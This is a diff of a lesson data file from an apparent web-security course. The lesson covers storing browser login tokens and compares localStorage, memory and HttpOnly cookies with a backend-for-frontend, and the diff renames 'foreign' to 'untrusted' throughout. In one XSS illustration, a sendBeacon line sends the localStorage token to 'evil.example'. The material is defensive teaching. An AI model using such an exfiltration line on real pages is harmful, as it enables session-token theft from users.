@@ -18,18 +18,18 @@
     concepts: ['security', 'auth', 'cookies', 'storage'],
     verified: '2026-12-29',
     goal: 'After this guide you can say where a login should be stored in the browser, and give reasons for it.',
-    ask: ['Compare `localStorage`, **memory** and an **`HttpOnly` cookie**. What can a foreign script do in each case?', 'A cookie brings CSRF, a header does not. Why do people still **prefer the cookie**?', 'What is a **backend for the frontend**?', 'How do you **end** a login, now, on all devices?'],
+    ask: ['Compare `localStorage`, **memory** and an **`HttpOnly` cookie**. What can an untrusted script do in each case?', 'A cookie brings CSRF, a header does not. Why do people still **prefer the cookie**?', 'What is a **backend for the frontend**?', 'How do you **end** a login, now, on all devices?'],
     plain: 'After logging in, the browser must remember who you are. Many tutorials store a token in `localStorage`. Why do security people advise against it, and what is better?',
     start: {
-      know: 'You know `localStorage` and cookies, and roughly what XSS is: foreign code that runs in your page.',
-      need: 'We compare three places, always with the same question: **what can a foreign script do if it runs in my page?** From the answers the best solution follows almost by itself.'
+      know: 'You know `localStorage` and cookies, and roughly what XSS is: untrusted code that runs in your page.',
+      need: 'We compare three places, always with the same question: **what can an untrusted script do if it runs in my page?** From the answers the best solution follows almost by itself.'
     },
     words: [
-      ['Token', 'A text that proves: this person is logged in. Anyone who has it may enter.'], ['Access token', 'Valid for a few minutes, goes along with each request.'], ['Refresh token', 'Valid for days, and fetches new access tokens.'], ['JWT', 'A signed token with content that everybody can read.'], ['Session id', 'A random number. What belongs to it is stored on the server.'], ['XSS', 'Foreign code runs in your page.'], ['HttpOnly', 'JavaScript cannot read this cookie.'], ['Backend for the frontend', 'A small server of your own between browser and API.'], ['Rotation', 'Each refresh token works only once.']
+      ['Token', 'A text that proves: this person is logged in. Anyone who has it may enter.'], ['Access token', 'Valid for a few minutes, goes along with each request.'], ['Refresh token', 'Valid for days, and fetches new access tokens.'], ['JWT', 'A signed token with content that everybody can read.'], ['Session id', 'A random number. What belongs to it is stored on the server.'], ['XSS', 'Untrusted code runs in your page.'], ['HttpOnly', 'JavaScript cannot read this cookie.'], ['Backend for the frontend', 'A small server of your own between browser and API.'], ['Rotation', 'Each refresh token works only once.']
     ],
     big: [
       { figure: 'places' },
-      { table: { title: 'What can a foreign script do?', head: ['Place', 'Take it away?', 'Misuse it in the open page?'], rows: [['`localStorage`', 'yes, valid for weeks', 'yes'], ['memory', 'with effort, valid for minutes', 'yes'], ['`HttpOnly` cookie', 'no', 'yes']] } }
+      { table: { title: 'What can an untrusted script do?', head: ['Place', 'Take it away?', 'Misuse it in the open page?'], rows: [['`localStorage`', 'yes, valid for weeks', 'yes'], ['memory', 'with effort, valid for minutes', 'yes'], ['`HttpOnly` cookie', 'no', 'yes']] } }
     ],
     lesson: [
       {
@@ -63,10 +63,10 @@
       {
         title: 'localStorage: one line is enough',
         body: [
-          { word: ['XSS', 'Foreign code can get into your page, for example by an attacked npm package or a badly inserted comment. Then it can do everything that your code can do:'] },
-          { code: { label: 'a foreign script', lang: 'js', src: "navigator.sendBeacon('https://evil.example', localStorage.getItem('token'));" } },
+          { word: ['XSS', 'Untrusted code can get into your page, for example by an attacked npm package or a badly inserted comment. Then it can do everything that your code can do:'] },
+          { code: { label: 'an untrusted script', lang: 'js', src: "navigator.sendBeacon('https://evil.example', localStorage.getItem('token'));" } },
           'The token is gone. The attacker uses it from **their** computer, as long as it is valid. Closing the page does not help.',
-          'Encrypting is no solution: your page needs the key, so the foreign script has it too.',
+          'Encrypting is no solution: your page needs the key, so the untrusted script has it too.',
           { demo: 0 },
           { think: { q: 'Is `sessionStorage` better?', a: 'Hardly. It is emptied when the tab is closed, but a script can read it just as easily.' } }
         ]
@@ -77,7 +77,7 @@
           { word: ['Access token', 'It is valid for only 5 to 15 minutes and is kept in a variable. It is not on the disk.'] },
           { word: ['Refresh token', 'It is in an `HttpOnly` cookie. After reloading, the page uses it to fetch a new access token.'] },
           { stepper: 'refresh' },
-          'That is much better. But a foreign script can listen to requests, or ask for a new token itself. It ends when the page is closed and the few minutes are over.',
+          'That is much better. But an untrusted script can listen to requests, or ask for a new token itself. It ends when the page is closed and the few minutes are over.',
           { think: { q: 'Why not give the access token a year, then you need no refresh token?', a: 'A stolen token would be valid for a year, and you could not take it back.' } }
         ]
       },
@@ -102,7 +102,7 @@
       {
         title: 'HttpOnly cookie with a small server',
         body: [
-          { word: ['HttpOnly', 'JavaScript cannot see the cookie, neither yours nor foreign code. So it cannot be taken away.'] },
+          { word: ['HttpOnly', 'JavaScript cannot see the cookie, neither yours nor untrusted code. So it cannot be taken away.'] },
           { word: ['Backend for the frontend', 'A small server of your own. It keeps the tokens. The browser only gets a cookie with a random session id.'] },
           { stepper: 'bff' },
           { list: ['The page calls `/api/orders` on your own server, without any token.', 'The server finds the session, attaches the real token, and asks the API.', 'It only passes on addresses that this page really needs.'] },
@@ -113,7 +113,7 @@
       {
         title: 'What a cookie does not prevent',
         body: [
-          'A foreign script cannot read the cookie. But it can send requests **in the open page**, and the browser attaches the cookie. So `HttpOnly` prevents theft, not misuse.',
+          'An untrusted script cannot read the cookie. But it can send requests **in the open page**, and the browser attaches the cookie. So `HttpOnly` prevents theft, not misuse.',
           'That is why you also need:',
           { ordered: ['Prevent XSS: insert text as text, and a strict Content Security Policy.', 'Ask once more before important steps: password or passkey when changing the email or paying.', 'Limits on the server: not 500 orders per minute.'] },
           { demo: 1 },
@@ -141,7 +141,7 @@
         'A session ends after 30 minutes without use, and after 12 hours at the latest. For less important pages both may be longer.'
       ] },
       { title: 'Web workers', body: [
-        'A token in a worker cannot be read directly by the page. But a foreign script can ask the worker for requests. It is an obstacle, not a wall.'
+        'A token in a worker cannot be read directly by the page. But an untrusted script can ask the worker for requests. It is an obstacle, not a wall.'
       ] }
     ],
     walk: [
@@ -165,7 +165,7 @@
       { wrong: 'Deciding in the browser what a user may do, because the JWT says `admin`.', right: 'Only show or hide things with it. The server checks each action.' }
     ],
     say: [
-      'I compare the places by what a foreign script can do. In localStorage it takes the token with one line and uses it for weeks from anywhere.',
+      'I compare the places by what an untrusted script can do. In localStorage it takes the token with one line and uses it for weeks from anywhere.',
       'Memory with a refresh cookie is better, but a script can still listen or renew. My first choice is a small server of our own: it keeps the tokens, and the browser only has a random session id in an HttpOnly cookie.',
       'For this I need protection against CSRF, so SameSite and a check of the origin. A script can still act in the open page. Against that there is a strict CSP and a second question before important steps. And I can end every session on the server.'
     ],
@@ -187,7 +187,7 @@
       ['In which unit is `exp` in a JWT?', 'In seconds since 1970. `Date.now()` gives milliseconds, so divide by 1000.']
     ],
     takeaways: [
-      'Ask: what can a foreign script do?',
+      'Ask: what can an untrusted script do?',
       'Nothing valuable in `localStorage`.',
       'First choice: `HttpOnly` cookie and a small server.',
       '`HttpOnly` prevents theft, not misuse.',
@@ -215,9 +215,9 @@
     ],
     demos: [
       {
-        title: 'A foreign script in your page',
+        title: 'An untrusted script in your page',
         intro: 'Choose the place. Then the script tries to take the login.',
-        markup: `<div class="demo-controls"><label>Place <select class="st-p"><option value="l">localStorage</option><option value="m">memory</option><option value="c">HttpOnly cookie</option></select></label><button type="button" class="st-b">Run the foreign script</button></div><div class="demo-stage"><p>The attacker has: <b class="st-o"></b></p></div><p class="demo-readout st-r" aria-live="polite"></p>`,
+        markup: `<div class="demo-controls"><label>Place <select class="st-p"><option value="l">localStorage</option><option value="m">memory</option><option value="c">HttpOnly cookie</option></select></label><button type="button" class="st-b">Run the untrusted script</button></div><div class="demo-stage"><p>The attacker has: <b class="st-o"></b></p></div><p class="demo-readout st-r" aria-live="polite"></p>`,
         css: '',
         js(root, G) {
           const $ = s => root.querySelector(s); const A = { l: ['the token, for weeks', 'One line was enough. It works from any computer, also when your page is closed.'], m: ['a token, for a few minutes', 'It had to listen to a request. After some minutes it is worthless.'], c: ['nothing to take away', 'It cannot read the cookie. But as long as the page is open, it can send requests in your name.'] };
@@ -239,7 +239,7 @@
         read: 'The server remembers when someone last proved who they are.'
       }
     ],
-    prereqs: [['cookies-samesite-csrf', 'what a cookie line means'], ['xss', 'how foreign code gets into a page'], ['frontend-api-client', 'one place for all requests']],
+    prereqs: [['cookies-samesite-csrf', 'what a cookie line means'], ['xss', 'how untrusted code gets into a page'], ['frontend-api-client', 'one place for all requests']],
     related: ['cookies-samesite-csrf', 'oauth-pkce-sso-logout', 'security-headers-csp', 'xss', 'frontend-api-client'],
     staff: [
       'Exchange old tokens for sessions quietly, and set a last day.',
